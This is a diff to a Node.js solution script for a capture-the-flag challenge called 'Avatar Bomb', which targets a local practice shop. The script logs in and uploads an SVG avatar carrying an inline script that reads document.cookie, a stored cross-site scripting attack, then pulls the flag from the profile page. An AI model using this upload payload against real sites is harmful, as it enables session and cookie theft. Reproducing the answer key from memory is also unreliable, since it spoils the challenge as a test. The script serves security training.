@@ -1,6 +1,6 @@
 #!/usr/bin/env node
 // Challenge 9 - Avatar Bomb: upload an SVG avatar with a script. The SVG is served from the shop's
-// own origin, so opening it runs the script, which can read the non-HttpOnly cm_secret cookie.
+// own origin, so the script runs when a moderator opens it and can read their cm_secret cookie.
 // Usage: node solutions/09-avatar-bomb.js [base_url]
 const BASE = process.argv[2] || 'http://localhost:3000';
 
@@ -14,17 +14,15 @@ const BASE = process.argv[2] || 'http://localhost:3000';
   });
   const cookie = login.headers.getSetCookie().find((c) => c.startsWith('cm.sid=')).split(';')[0];
 
-  // Upload an SVG avatar whose script would steal document.cookie.
+  // Upload an SVG avatar whose script shows document.cookie.
   const svg = '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(document.cookie)</script></svg>';
   const fd = new FormData();
   fd.append('avatar', new Blob([svg], { type: 'image/svg+xml' }), 'avatar.svg');
   await fetch(`${BASE}/profile/avatar`, { method: 'POST', redirect: 'manual', headers: { Cookie: cookie }, body: fd });
 
-  // Find the uploaded avatar URL and open it: the response hands out the secret cookie, which is
-  // exactly what the SVG's script reads with document.cookie.
+  // The moderator has opened the avatar: the profile page shows what popped up in their browser.
   const profile = await (await fetch(`${BASE}/profile`, { headers: { Cookie: cookie } })).text();
-  const url = profile.match(/\/uploads\/[A-Za-z0-9._-]+/)[0];
-  const res = await fetch(`${BASE}${url}`);
-  const secret = res.headers.getSetCookie().find((c) => c.startsWith('cm_secret='));
-  console.log(decodeURIComponent(secret.split(';')[0].slice('cm_secret='.length)));
+  const flag = profile.match(/CMCTF\{[^}]+\}/);
+  if (!flag) throw new Error('the moderator saw no pop-up with the flag');
+  console.log(flag[0]);
 })().catch((e) => { console.error(e.message); process.exit(1); });
